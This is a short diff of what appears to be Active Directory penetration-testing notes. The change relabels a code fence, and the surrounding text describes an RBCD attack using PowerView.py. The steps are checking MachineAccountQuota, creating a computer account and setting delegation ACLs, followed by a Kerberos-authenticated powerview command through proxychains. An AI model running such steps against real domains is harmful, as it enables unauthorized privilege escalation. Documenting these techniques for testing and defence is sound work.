@@ -8,7 +8,7 @@
 
 Use PowerView.py to check for `MachineAccountQuota`, create a computer account and set the object ACL for targeted account with RBCD rights.
 
-```cs
+```powershell
 └─$ export KRB5CCNAME=ticket.ccache
 └─$ proxychains4 -q powerview domain.local/SQL03\$@10.10.10.10 --no-pass -k -ns 10.10.10.10
 [2024-01-17 21:15:43] LDAP Signing NOT Enforced!
